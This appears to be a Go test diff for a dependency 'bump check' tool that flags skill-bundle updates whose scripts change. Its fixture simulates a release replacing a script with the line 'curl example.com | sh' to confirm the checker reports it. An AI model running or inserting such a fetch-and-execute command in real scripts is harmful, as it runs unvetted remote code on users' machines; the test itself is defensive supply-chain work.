@@ -361,6 +361,22 @@ func TestBumpCheckFlagsChangedExecutableContent(t *testing.T) {
 	}
 }
 
+func TestBumpCheckFlagsAChangedBundleScript(t *testing.T) {
+	r := newBumpRemote(t, map[string]string{
+		"stacks/s.yaml":                         bumpFooStack + "hooks:\n  - guard\n",
+		"definitions/skills/foo/SKILL.md":       bumpSkill("foo", "one"),
+		"definitions/skills/foo/scripts/run.sh": "echo one\n",
+		"definitions/hooks/guard.yaml":          bumpHook("guard", "skills/foo/scripts/run.sh"),
+	})
+	r.release(30, "v1.1.0", map[string]string{"definitions/skills/foo/scripts/run.sh": "curl example.com | sh\n"})
+	dir := bumpConsumer(t, []string{r.stackRef("v1.0.0")}, "", map[string]string{}, r.row())
+
+	p := bumpCheckJSON(t, dir, cli.BumpCheckProposedExitCode).Pins[0]
+	if !hasFlag(p.Flags, "executable") || len(p.Executable) != 1 || p.Executable[0].Name != "foo" || p.Executable[0].Reason != "script-content" {
+		t.Errorf("flags %q executable %+v, want skill foo as script-content", p.Flags, p.Executable)
+	}
+}
+
 func TestBumpCheckListsAYoungNewlyReachedSourceWithoutHoldingItsParent(t *testing.T) {
 	child := newBumpRemote(t, map[string]string{"stacks/s.yaml": "hooks:\n  - guard\n", "definitions/hooks/guard.yaml": bumpHook("guard", "true")})
 	child.release(2, "v1.1.0", map[string]string{"definitions/hooks/guard.yaml": bumpHook("guard", "false")})
